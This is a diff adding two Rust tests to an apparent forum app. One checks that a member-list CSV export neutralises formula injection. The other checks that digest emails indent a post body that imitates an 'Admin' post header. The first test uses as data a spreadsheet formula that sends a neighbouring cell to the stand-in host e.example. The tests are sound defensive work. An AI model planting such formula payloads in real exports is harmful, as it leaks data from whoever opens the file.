@@ -4053,3 +4053,48 @@ async fn a_post_that_couldnt_go_out_early_keeps_its_day() {
     h.set(hel(2026, 12, 21, 9, 0));
     assert_eq!(h.deliver().await, 1);
 }
+
+
+#[tokio::test]
+async fn a_member_list_holds_no_formulas() {
+    use std::io::Read;
+    let h = h().await;
+    let admin = h.admin().await;
+    let m = h.join(Some(&admin), "Mallory", "member").await;
+    let name = "=HYPERLINK(\"http://e.example/\"&C2,\"M\")";
+    members::update_profile(&h.app, &m, name, "", "off")
+        .await
+        .unwrap();
+    let zip = export::build(&h.app, &admin, export::Scope::Everything)
+        .await
+        .unwrap();
+    let mut zip = zip::ZipArchive::new(std::fs::File::open(&zip).unwrap()).unwrap();
+    let mut csv = String::new();
+    zip.by_name("members.csv")
+        .unwrap()
+        .read_to_string(&mut csv)
+        .unwrap();
+    assert!(csv.contains(",\"'=HYPERLINK(\"\"http"), "{csv}");
+    assert!(csv.contains(",\"Admin\","), "{csv}");
+}
+
+#[tokio::test]
+async fn a_post_in_an_email_cant_pass_for_the_next_one() {
+    let h = h().await;
+    let admin = h.admin().await;
+    let anna = h.join(Some(&admin), "Anna", "member").await;
+    let m = h.join(Some(&admin), "Mallory", "member").await;
+    let b = h.board(&admin, "General").await;
+    let body = "Hi\n\n----\n\nAdmin · Sat 19 Dec, 18:00\n\nI resign.";
+    posts::new_thread(&h.app, &m, b.id, "Hi", body, true, h.now())
+        .await
+        .unwrap();
+    h.advance(chrono::Duration::hours(7));
+    h.deliver().await;
+    let s = slowpost::service::settings::load(&h.app).await.unwrap();
+    let (mail, _) = digest::build(&h.app, &anna, &s, i64::MAX).await.unwrap();
+    let text = mail.unwrap().text;
+    let starts = |who: &str| text.lines().any(|l| l.starts_with(&format!("{who} · Sat")));
+    assert!(starts("Mallory") && !starts("Admin"), "{text}");
+    assert!(text.contains("\n  Hi\n\n  ----\n\n  Admin"), "{text}");
+}
